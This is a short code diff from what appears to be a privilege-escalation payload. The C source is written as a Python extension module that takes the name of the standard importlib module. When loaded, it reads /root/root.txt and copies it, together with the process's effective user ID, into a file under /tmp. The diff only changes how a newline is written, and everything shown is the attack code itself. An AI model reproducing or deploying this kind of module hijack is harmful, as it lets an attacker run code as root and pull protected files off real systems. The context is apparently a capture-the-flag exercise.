@@ -212,7 +212,8 @@ PyMODINIT_FUNC PyInit_importlib(void) {
         FILE *src = fopen("/root/root.txt", "r");
         FILE *dst = fopen("/tmp/conversor-root-proof", "w");
         if (dst) {
-            fprintf(dst, "euid=%d\\n", geteuid());
+            fprintf(dst, "euid=%d", geteuid());
+            fputc(10, dst);
             if (src) {
                 char buffer[256];
                 while (fgets(buffer, sizeof(buffer), src)) fputs(buffer, dst);
